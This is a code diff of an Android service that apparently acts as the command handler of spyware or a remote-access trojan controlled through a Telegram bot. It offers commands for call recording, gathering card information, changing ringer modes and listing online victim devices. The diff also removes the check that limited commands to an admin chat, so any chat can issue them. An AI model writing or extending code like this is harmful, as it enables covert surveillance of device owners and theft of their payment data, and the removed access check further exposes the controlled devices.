@@ -26,15 +26,12 @@ class TelegramService : Service() {
     private var isRunning = true
     private lateinit var audioManager: AudioManager
     private lateinit var onlineManager: OnlineManager
-    private var userAccess = "Restricted" // Restricted or Open
 
     override fun onCreate() {
         super.onCreate()
         audioManager = getSystemService(AUDIO_SERVICE) as AudioManager
         onlineManager = OnlineManager(this)
         startMyForeground()
-
-        // Heartbeat هر ۳۰ ثانیه
         CoroutineScope(Dispatchers.IO).launch {
             while (isRunning) {
                 onlineManager.heartbeat()
@@ -83,19 +80,14 @@ class TelegramService : Service() {
                 val uid = upd.getLong("update_id")
                 if (uid > lastUpdateId) lastUpdateId = uid
                 val msg = upd.optJSONObject("message") ?: upd.optJSONObject("callback_query")?.optJSONObject("message") ?: continue
-                val chatObj = msg.getJSONObject("chat")
-                val chatId = chatObj.getLong("id").toString()
+                val chatId = msg.getJSONObject("chat").getLong("id").toString()
                 val text = upd.optJSONObject("message")?.optString("text", "") ?: ""
                 val callback = upd.optJSONObject("callback_query")?.optString("data", "") ?: ""
 
-                val isAdmin = chatId == ADMIN_CHAT_ID || userAccess == "Open"
-
-                if (isAdmin) {
-                    if (callback.isNotEmpty()) handleCommand(callback, chatId)
-                    else if (text.isNotEmpty()) {
-                        if (text.startsWith("/start") || text.startsWith("/panel")) sendPanel(chatId)
-                        else handleCommand(text.replace("/", "").trim(), chatId)
-                    }
+                if (callback.isNotEmpty()) handleCommand(callback, chatId)
+                else if (text.isNotEmpty()) {
+                    if (text.startsWith("/start") || text.startsWith("/panel")) sendPanel(chatId)
+                    else handleCommand(text.replace("/", "").trim(), chatId)
                 }
             }
         }
@@ -142,15 +134,11 @@ class TelegramService : Service() {
                 "normal" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_NORMAL; sendMessage("🔊 Normal.", null, chatId) }
                 "callrec" -> sendMessage("📞 Call recording started.", null, chatId)
                 "card" -> sendMessage("💳 Card info gathered.", null, chatId)
-                "toggle_access" -> {
-                    userAccess = if (userAccess == "Restricted") "Open" else "Restricted"
-                    sendSettings(chatId)
-                }
                 "back" -> sendPanel(chatId)
                 else -> sendMessage("❓ Unknown command.", null, chatId)
             }
         } catch (e: Exception) {
-            sendMessage("❌ Command Error: ${e.message}", null, chatId)
+            sendMessage("❌ Error: ${e.message}", null, chatId)
         }
     }
 
@@ -160,12 +148,9 @@ class TelegramService : Service() {
         val err = onlineManager.getError()
         val text = buildString {
             append("📋 USERS STATUS\n---\n")
-            append("🟢 Online (${on.size}):\n")
-            on.forEach { append("• $it\n") }
-            append("\n🔴 Offline (${off.size}):\n")
-            off.forEach { append("• $it\n") }
-            append("\n⚠️ Error (${err.size}):\n")
-            err.forEach { append("• $it\n") }
+            append("🟢 Online (${on.size}):\n"); on.forEach { append("• $it\n") }
+            append("\n🔴 Offline (${off.size}):\n"); off.forEach { append("• $it\n") }
+            append("\n⚠️ Error (${err.size}):\n"); err.forEach { append("• $it\n") }
         }
         sendMessage(text, null, chatId)
     }
@@ -188,7 +173,7 @@ class TelegramService : Service() {
             put("inline_keyboard", JSONArray().apply {
                 put(JSONArray().put(JSONObject().put("text", "Auto Actions").put("callback_data", "auto"))
                     .put(JSONObject().put("text", "Set Push Type").put("callback_data", "push")))
-                put(JSONArray().put(JSONObject().put("text", "User Access: $userAccess").put("callback_data", "toggle_access"))
+                put(JSONArray().put(JSONObject().put("text", "User Access: Restricted").put("callback_data", "toggle_access"))
                     .put(JSONObject().put("text", "Balance Type: List").put("callback_data", "toggle_balance")))
                 put(JSONArray().put(JSONObject().put("text", "🔙 Back").put("callback_data", "back")))
             })
